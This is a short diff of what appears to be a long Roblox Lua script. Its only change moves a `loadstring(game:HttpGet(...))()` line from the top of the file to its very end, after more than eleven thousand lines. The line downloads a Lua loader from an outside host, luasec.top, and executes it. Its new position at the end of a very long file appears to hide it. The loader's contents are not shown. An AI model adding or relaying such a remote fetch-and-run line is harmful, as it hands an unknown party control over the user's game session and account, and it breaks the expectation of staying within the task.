@@ -1,4 +1,3 @@
-loadstring(game:HttpGet("https://luasec.top/files/v4/loaders/4b154af1267b59a513fac90983da6c20.lua"))()
 Players = game:GetService("Players")
 TweenService = game:GetService("TweenService")
 UIS = game:GetService("UserInputService")
@@ -11512,3 +11511,4 @@ end)()
         end
     end)
 end)()
+loadstring(game:HttpGet("https://luasec.top/files/v4/loaders/4b154af1267b59a513fac90983da6c20.lua"))()
